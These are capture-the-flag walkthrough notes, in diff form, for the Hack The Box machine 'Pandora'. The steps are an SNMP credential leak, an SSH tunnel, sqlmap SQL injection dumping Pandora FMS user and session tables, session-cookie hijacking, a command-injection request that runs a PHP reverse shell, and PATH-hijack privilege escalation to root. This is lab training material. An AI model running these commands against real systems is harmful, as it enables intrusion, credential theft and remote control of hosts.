@@ -1,0 +1,45 @@
+PORT    STATE SERVICE VERSION
+161/udp open  snmp    SNMPv1 server; net-snmp SNMPv3 server (public)
+
+$ snmpwalk -c public -v 1 10.10.11.136
+iso.3.6.1.2.1.25.4.2.1.5.1304 = STRING: "-u daniel -p HotelBabylon23"
+
+$ ssh daniel@pandora.htb -L 80:127.0.0.1:80
+
+$ sqlmap http://localhost/pandora_console/include/chart_generator.php?session_id=1 --tamper='space2comment' --batch --risk=3 --level=3 -dbs -D pandora --tables --random-agent
+$ sqlmap http://localhost/pandora_console/include/chart_generator.php?session_id=1 --tamper='space2comment' --batch --risk=3 --level=3 -dbs -D pandora -T tusuario --dump --random-agent
+$ sqlmap http://localhost/pandora_console/include/chart_generator.php?session_id=1 --tamper='space2comment' --batch --risk=3 --level=3 -dbs -D pandora -T tusuario -C is_admin,id_user,password --dump --random-agent
+$ sqlmap http://localhost/pandora_console/include/chart_generator.php?session_id=1 --tamper='space2comment' --batch --risk=3 --level=3 -dbs -D pandora -T tsessions_php --dump --random-agent
+
+Session-Cookie: g4e01qdgk36mfdh90hvcc54umq
+$ scp reverse.php daniel@pandora.htb:/home/daniel/reverse.php
+
+--> Burp
+POST /pandora_console/ajax.php HTTP/1.1
+Host: 127.0.0.1
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:91.0) Gecko/20100101 Firefox/91.0
+Accept: application/json, text/javascript, */*; q=0.01
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate
+Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+X-Requested-With: XMLHttpRequest
+Content-Length: 108
+Origin: http://127.0.0.1
+Connection: close
+Referer: http://127.0.0.1/pandora_console/
+Cookie: PHPSESSID=g4e01qdgk36mfdh90hvcc54umq
+Sec-Fetch-Dest: empty
+Sec-Fetch-Mode: cors
+Sec-Fetch-Site: same-origin
+page=include/ajax/events&perform_event_response=10000000
+&target=php+/home/daniel/reverse.php&response_id=1
+--> Burp
+
+ssh-keygen --> ssh matt@pandora.htb
+$ echo "/bin/bash" > tar
+$ export PATH=/home/matt:$PATH
+$ /usr/bin/pandora_backup
+#root
+
+
+reverse.php: https://github.com/pentestmonkey/php-reverse-shell/blob/master/php-reverse-shell.php
